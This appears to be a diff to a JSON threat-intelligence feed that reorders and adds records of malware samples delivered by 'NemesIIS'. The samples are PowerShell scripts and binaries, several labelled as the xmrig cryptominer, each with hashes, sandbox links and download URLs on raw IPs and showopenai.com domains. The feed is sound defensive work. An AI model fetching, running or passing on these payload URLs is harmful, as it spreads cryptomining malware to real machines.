-      "sha256": "0708142da1fe622616de64df04e2ea25f7f121b330c818523ddb3ef5e8b01529",
-      "file_name": "h.ps1",
-      "type": "script",
-      "size": 54492,
-      "url": "http://123.206.75.52:80/ac8cfa1bd.aspx",
-      "virustotal": "0/60",
-      "sandbox_report": "https://tria.ge/261214-ahrjjabz4j",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "e993d43f83f70bc8d9820de2e403f51de9eac61b8d42960a5ab8e8504c74a5af",
-      "file_name": "h.ps1",
-      "type": "script",
-      "size": 54480,
-      "url": "http://107.1.223.157:80/a51a96149.aspx",
-      "virustotal": "0/60",
-      "sandbox_report": "https://tria.ge/261214-ak3pksax4t",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "2898dd676aed41a53f8c903b43673e66630daedeb40c614be6994b98a337f2a0",
-      "file_name": "h.ps1",
-      "type": "script",
-      "size": 57532,
-      "url": "http://107.1.223.157:80/a51a96149.aspx",
-      "virustotal": "0/60",
-      "sandbox_report": "https://tria.ge/261214-nx5atsf19n",
+      "sha256": "df9c541c06e814a4ba288aeed9e784646bd7b5e3232eb02d6fe36f40e2517209",
+      "file_name": "gps.zip",
+      "type": "binary",
+      "size": 175104,
+      "url": "http://168.199.21.69/gps.zip",
       "delivered_by": "NemesIIS"
     },
     {
@@ -55311,13 +55430,43 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "21c738819e5777c00018ef32c7cd6d3cb1da70f240aed22ed04c11c3555ce2c1",
-      "file_name": "h.ps1.decoded",
+      "sha256": "2898dd676aed41a53f8c903b43673e66630daedeb40c614be6994b98a337f2a0",
+      "file_name": "h.ps1",
       "type": "script",
-      "size": 40869,
+      "size": 57532,
+      "url": "http://107.1.223.157:80/a51a96149.aspx",
+      "virustotal": "0/60",
+      "sandbox_report": "https://tria.ge/261214-nx5atsf19n",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "e993d43f83f70bc8d9820de2e403f51de9eac61b8d42960a5ab8e8504c74a5af",
+      "file_name": "h.ps1",
+      "type": "script",
+      "size": 54480,
+      "url": "http://107.1.223.157:80/a51a96149.aspx",
+      "virustotal": "0/60",
+      "sandbox_report": "https://tria.ge/261214-ak3pksax4t",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "0708142da1fe622616de64df04e2ea25f7f121b330c818523ddb3ef5e8b01529",
+      "file_name": "h.ps1",
+      "type": "script",
+      "size": 54492,
       "url": "http://123.206.75.52:80/ac8cfa1bd.aspx",
-      "virustotal": "3/61",
-      "sandbox_report": "https://tria.ge/261214-ahq8rsbz3r",
+      "virustotal": "0/60",
+      "sandbox_report": "https://tria.ge/261214-ahrjjabz4j",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "00e1f0ca36155fec58f153709cb2daea0dd71ab84f3fb254d42ed8760d5d0804",
+      "file_name": "h.ps1",
+      "type": "script",
+      "size": 50096,
+      "url": "http://108.181.168.179:80/a714b060f.aspx",
+      "virustotal": "0/59",
+      "sandbox_report": "https://tria.ge/261213-tf61zsex31",
       "delivered_by": "NemesIIS"
     },
     {
@@ -55328,17 +55477,6 @@
       "url": "http://107.1.223.157:80/a51a96149.aspx",
       "virustotal": "3/61",
       "sandbox_report": "https://tria.ge/261214-m18a8a1t5p",
-      "family": "xmrig",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "3d3c6c4638558c6319d4ab9a5795cf47638cdf803f82051f02979510dcf54240",
-      "file_name": "h.ps1.decoded",
-      "type": "script",
-      "size": 43147,
-      "url": "http://107.1.223.157:80/a51a96149.aspx",
-      "virustotal": "4/61",
-      "sandbox_report": "https://tria.ge/261214-nwptra1x2p",
       "family": "xmrig",
       "delivered_by": "NemesIIS"
     },
@@ -55374,6 +55512,27 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "21c738819e5777c00018ef32c7cd6d3cb1da70f240aed22ed04c11c3555ce2c1",
+      "file_name": "h.ps1.decoded",
+      "type": "script",
+      "size": 40869,
+      "url": "http://123.206.75.52:80/ac8cfa1bd.aspx",
+      "virustotal": "3/61",
+      "sandbox_report": "https://tria.ge/261214-ahq8rsbz3r",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "3d3c6c4638558c6319d4ab9a5795cf47638cdf803f82051f02979510dcf54240",
+      "file_name": "h.ps1.decoded",
+      "type": "script",
+      "size": 43147,
+      "url": "http://107.1.223.157:80/a51a96149.aspx",
+      "virustotal": "4/61",
+      "sandbox_report": "https://tria.ge/261214-nwptra1x2p",
+      "family": "xmrig",
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "a05b355ece5390d45d4711bedd520aa500862369acc77018cd0a8a334cbe71dd",
       "file_name": "helena_dig.py",
       "type": "script",
@@ -55384,13 +55543,13 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "fc100046d4e95e5b12348096f78d31eb29fa8bf66c18d64d987d11dd7201d0d2",
+      "sha256": "6e299100c245690583674f293ab567894fd1a241cbaaef7456c6385a8e898390",
       "file_name": "install.ps1",
       "type": "script",
-      "size": 95024,
-      "url": "https://sync.showopenai.com/install.ps1",
+      "size": 97027,
+      "url": "http://cdn.showopenai.com:8081/install.ps1",
       "virustotal": "2/61",
-      "sandbox_report": "https://tria.ge/261219-afzgcsed62",
+      "sandbox_report": "https://tria.ge/261219-njsd4sxx6r",
       "family": "xmrig",
       "delivered_by": "NemesIIS"
     },
@@ -55405,17 +55564,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "0378ac18733fcb94d0a48792edac6d2292b0cd899236160c888676cb599c062b",
-      "file_name": "install.ps1",
-      "type": "script",
-      "size": 93811,
-      "url": "http://156.246.93.111:8081/install.ps1",
-      "virustotal": "2/61",
-      "sandbox_report": "https://tria.ge/261216-w431cahz9z",
-      "family": "xmrig",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "a5eb6d31dfb5f7ccc79cc77872aa5f5b5c02a47e4650cd5add57e819891af65d",
       "file_name": "install.ps1",
       "type": "script",
@@ -55427,13 +55575,24 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "6e299100c245690583674f293ab567894fd1a241cbaaef7456c6385a8e898390",
+      "sha256": "0378ac18733fcb94d0a48792edac6d2292b0cd899236160c888676cb599c062b",
       "file_name": "install.ps1",
       "type": "script",
-      "size": 97027,
-      "url": "http://cdn.showopenai.com:8081/install.ps1",
+      "size": 93811,
+      "url": "http://156.246.93.111:8081/install.ps1",
       "virustotal": "2/61",
-      "sandbox_report": "https://tria.ge/261219-njsd4sxx6r",
+      "sandbox_report": "https://tria.ge/261216-w431cahz9z",
+      "family": "xmrig",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "fc100046d4e95e5b12348096f78d31eb29fa8bf66c18d64d987d11dd7201d0d2",
+      "file_name": "install.ps1",
+      "type": "script",
+      "size": 95024,
+      "url": "https://sync.showopenai.com/install.ps1",
+      "virustotal": "2/61",
+      "sandbox_report": "https://tria.ge/261219-afzgcsed62",
       "family": "xmrig",
       "delivered_by": "NemesIIS"
     },
@@ -55814,6 +55973,7 @@
     "http://160.119.71.127/bins/win.exe",
     "http://167.88.170.207/g.bin",
     "http://167.88.170.207/xtest.txt",
+    "http://168.199.21.69/gps.zip",
     "http://2.27.12.86:8090/file/agent.exe",
     "http://2.27.12.86:8090/file/wuauclt.exe",
     "http://45.39.198.18:8081/xmrig.exe.gz",
